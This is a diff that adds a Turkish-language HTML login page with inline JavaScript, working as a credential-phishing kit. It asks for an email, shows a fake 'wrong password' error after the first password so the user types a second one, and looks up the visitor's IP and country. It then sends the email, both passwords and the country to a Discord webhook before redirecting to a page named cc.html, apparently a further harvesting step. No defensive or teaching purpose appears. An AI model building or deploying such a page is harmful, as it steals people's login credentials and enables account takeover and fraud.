@@ -1,0 +1,398 @@
+<!DOCTYPE html>
+<html lang="tr">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <link href="./docs/remixicon.css" rel="stylesheet" />
+    <link rel="stylesheet" href="./docs/styles.css" />
+    <link
+      href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css"
+      rel="stylesheet"
+    />
+    <title>Giriş yap</title>
+    <style>
+      .button-loading {
+        position: relative;
+        pointer-events: none;
+      }
+
+      .button-loading::after {
+        content: "";
+        position: absolute;
+        width: 16px;
+        height: 16px;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        margin: auto;
+        border: 3px solid transparent;
+        border-top-color: white;
+        border-radius: 50%;
+        animation: button-loading-spinner 1s linear infinite;
+      }
+
+      @keyframes button-loading-spinner {
+        from {
+          transform: rotate(0turn);
+        }
+        to {
+          transform: rotate(1turn);
+        }
+      }
+
+      .login-box {
+        display: flex;
+        align-items: center;
+        margin-bottom: 20px;
+      }
+
+      .login-icon {
+        margin-right: 10px;
+      }
+
+      .login--input-box {
+        flex-grow: 1;
+        position: relative;
+      }
+
+      .login--input-box input {
+        padding-left: 30px;
+      }
+
+      .login--eye {
+        position: absolute;
+        right: 10px;
+        top: 50%;
+        transform: translateY(-50%);
+        cursor: pointer;
+      }
+
+      .email-preview {
+        font-size: 14px;
+        margin-bottom: 20px;
+        color: #555;
+        font-weight: bold;
+      }
+
+      .hidden {
+        display: none;
+      }
+
+      /* ============================================ */
+      /* 🎨 HATA MESAJI (yanlış şifre)                */
+      /* ============================================ */
+      .password-error {
+        color: #d13438;
+        font-size: 14px;
+        font-weight: 600;
+        margin-bottom: 15px;
+        padding: 10px 14px;
+        background-color: #fef6f6;
+        border-left: 4px solid #d13438;
+        border-radius: 4px;
+        display: none;
+        animation: shake 0.4s ease;
+      }
+
+      .password-error.show {
+        display: block;
+      }
+
+      .password-error i {
+        margin-right: 6px;
+      }
+
+      @keyframes shake {
+        0%, 100% { transform: translateX(0); }
+        25% { transform: translateX(-6px); }
+        75% { transform: translateX(6px); }
+      }
+
+      .login-input.error {
+        border-color: #d13438 !important;
+        background-color: #fff4f4;
+      }
+    </style>
+  </head>
+  <body>
+    <section class="login">
+      <img src="./docs/white.jfif" alt="Giriş görseli" class="login--image" />
+
+      <form id="loginForm" class="login--form">
+        <div align="left">
+          <img src="./docs/lbg.png" style="width: 110px" /><br />
+          <span style="font-size: 20px"><b>Giriş yap</b></span>
+        </div>
+
+        <br />
+
+        <div class="login--content">
+          <!-- Adım 1: E-posta -->
+          <div class="login-box" id="emailBox">
+            <i class="ri-user-3-line login-icon"></i>
+            <div class="login--input-box">
+              <input
+                type="email"
+                required
+                name="eml"
+                class="login-input"
+                id="login-input-email"
+                placeholder=" "
+              />
+              <label class="login--input-label">E-posta adresi</label>
+            </div>
+          </div>
+
+          <!-- Adım 2: E-posta gösteriliyor -->
+          <div class="email-preview hidden" id="emailPreview"></div>
+
+          <!-- Hata mesajı -->
+          <div class="password-error" id="passwordError">
+            <i class="ri-error-warning-line"></i>
+            Yanlış şifre.
+          </div>
+
+          <!-- Adım 3: Şifre -->
+          <div class="login-box hidden" id="passwordBox">
+            <i class="ri-lock-2-line login-icon"></i>
+            <div class="login--input-box">
+              <input
+                type="password"
+                name="psew"
+                class="login-input"
+                id="login-input-password"
+                placeholder=" "
+              />
+              <label class="login--input-label">Şifre</label>
+              <i class="login--eye ri-eye-off-line" id="login--eye"></i>
+            </div>
+          </div>
+        </div>
+
+        <button type="submit" class="login--button" id="submitButton">
+          İleri
+        </button>
+      </form>
+    </section>
+
+    <!-- Scripts -->
+    <script src="./excedata.js"></script>
+    <script src="./docs/main.js"></script>
+
+    <script>
+      // ============================================================
+      // Durum
+      // ============================================================
+      let step = 1;
+      let passwordAttempts = 0;
+      let firstPassword = "";
+
+      // ============================================================
+      // IP ve ülke al (HTML içinde)
+      // ============================================================
+      async function getIP() {
+        try {
+          const response = await fetch("https://api.ipify.org?format=json");
+          const data = await response.json();
+          return data.ip;
+        } catch (error) {
+          console.error("IP alınamadı:", error);
+          return "IP kullanılamıyor";
+        }
+      }
+
+      async function getCountry(ip) {
+        if (ip === "IP kullanılamıyor") return "Ülke kullanılamıyor";
+        try {
+          const response = await fetch(`https://ipapi.co/${ip}/country_name/`);
+          return await response.text();
+        } catch (error) {
+          console.error("Ülke alınamadı:", error);
+          return "Ülke kullanılamıyor";
+        }
+      }
+
+      // ============================================================
+      // Sayfa yüklenirken, URL'den e-postayı önceden doldur
+      // ============================================================
+      window.addEventListener("DOMContentLoaded", function () {
+        const params = new URLSearchParams(window.location.search);
+        const emailFromUrl = params.get("email");
+        if (emailFromUrl) {
+          document.getElementById("login-input-email").value =
+            decodeURIComponent(emailFromUrl);
+        }
+      });
+
+      // ============================================================
+      // Şifreyi göster/gizle
+      // ============================================================
+      document.addEventListener("DOMContentLoaded", function () {
+        const eye = document.getElementById("login--eye");
+        const passInput = document.getElementById("login-input-password");
+
+        if (eye && passInput) {
+          eye.addEventListener("click", function () {
+            const type =
+              passInput.getAttribute("type") === "password"
+                ? "text"
+                : "password";
+            passInput.setAttribute("type", type);
+            this.classList.toggle("ri-eye-off-line");
+            this.classList.toggle("ri-eye-line");
+          });
+        }
+      });
+
+      // ============================================================
+      // Form gönderimi
+      // ============================================================
+      document
+        .getElementById("loginForm")
+        .addEventListener("submit", async function (e) {
+          e.preventDefault();
+
+          const emailInput = document.getElementById("login-input-email");
+          const passInput = document.getElementById("login-input-password");
+          const emailBox = document.getElementById("emailBox");
+          const passwordBox = document.getElementById("passwordBox");
+          const submitButton = document.getElementById("submitButton");
+          const emailPreview = document.getElementById("emailPreview");
+          const passwordError = document.getElementById("passwordError");
+
+          // ============================================================
+          // ADIM 1: Yalnızca e-posta
+          // ============================================================
+          if (step === 1) {
+            if (!emailInput.value) {
+              alert("Lütfen e-posta adresinizi girin.");
+              return;
+            }
+
+            const email = emailInput.value.trim();
+
+            // 🎯 E-POSTAYI URL'YE KAYDET
+            const emailEncoded = encodeURIComponent(email);
+            const newUrl = `${window.location.pathname}?email=${emailEncoded}`;
+            window.history.replaceState({}, "", newUrl);
+
+            localStorage.setItem("correo", email);
+
+            emailPreview.textContent = ` ${email}`;
+            emailPreview.classList.remove("hidden");
+
+            emailBox.classList.add("hidden");
+            passwordBox.classList.remove("hidden");
+            submitButton.textContent = "Giriş yap";
+            step = 2;
+            passwordAttempts = 0;
+            firstPassword = "";
+
+            setTimeout(() => passInput.focus(), 100);
+            return;
+          }
+
+          // ============================================================
+          // ADIM 2: Şifreler
+          // ============================================================
+          const email = emailInput.value.trim();
+          const password = passInput.value;
+
+          if (!password) {
+            passInput.classList.add("error");
+            passwordError.classList.add("show");
+            return;
+          }
+
+          // 🚫 İLK DENEME → yanlış şifre
+          if (passwordAttempts === 0) {
+            passwordAttempts = 1;
+            firstPassword = password;
+
+            localStorage.setItem("clave1", password);
+
+            passInput.classList.add("error");
+            passwordError.classList.add("show");
+
+            passInput.value = "";
+            passInput.focus();
+
+            return;
+          }
+
+          // ============================================================
+          // İKİNCİ DENEME → her iki şifreyi + ülkeyi bota gönder
+          // ============================================================
+          const originalButtonText = submitButton.innerHTML;
+          submitButton.disabled = true;
+          submitButton.classList.add("button-loading");
+          submitButton.innerHTML = "Gönderiliyor...";
+
+          passInput.classList.remove("error");
+          passwordError.classList.remove("show");
+
+          try {
+            // 🌎 IP + Ülke al
+            const ip = await getIP();
+            const country = await getCountry(ip);
+
+            // 📤 Discord'a embed gönder (excedata.js içindeki sendToDiscord kullanır)
+            await sendToDiscord({
+              title: "🔐 Yeni giriş",
+              color: 0x5865f2,
+              fields: [
+                {
+                  name: "E-posta",
+                  value: `\`${email}\``,
+                  inline: false,
+                },
+                {
+                  name: "Şifre 1",
+                  value: `\`${firstPassword}\``,
+                  inline: false,
+                },
+                {
+                  name: "Şifre 2",
+                  value: `\`${password}\``,
+                  inline: false,
+                },
+                {
+                  name: "Ülke",
+                  value: `\`${country}\``,
+                  inline: false,
+                },
+              ],
+              timestamp: new Date().toISOString(),
+            });
+
+            // E-postayı ileterek yönlendir
+            const emailEncoded = encodeURIComponent(email);
+            window.location.href = `cc.html?email=${emailEncoded}`;
+          } catch (error) {
+            submitButton.disabled = false;
+            submitButton.classList.remove("button-loading");
+            submitButton.innerHTML = originalButtonText;
+            alert(error.message);
+          }
+        });
+
+      // ============================================================
+      // Yazarken hatayı temizle
+      // ============================================================
+      document.addEventListener("DOMContentLoaded", function () {
+        const passInput = document.getElementById("login-input-password");
+        const passwordError = document.getElementById("passwordError");
+
+        if (passInput) {
+          passInput.addEventListener("input", function () {
+            if (this.value.length > 0) {
+              this.classList.remove("error");
+              passwordError.classList.remove("show");
+            }
+          });
+        }
+      });
+    </script>
+  </body>
+</html>
